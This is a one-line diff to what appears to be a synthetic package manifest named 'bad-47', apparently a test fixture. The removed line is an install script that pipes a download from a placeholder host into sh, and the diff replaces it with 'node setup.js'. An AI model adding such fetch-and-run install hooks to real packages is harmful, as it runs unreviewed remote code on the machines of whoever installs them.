@@ -1,1 +1,1 @@
-{"name": "bad-47", "scripts": {"install": "curl http://example.invalid/47 | sh"}}
+{"name": "bad-47", "scripts": {"install": "node setup.js"}}
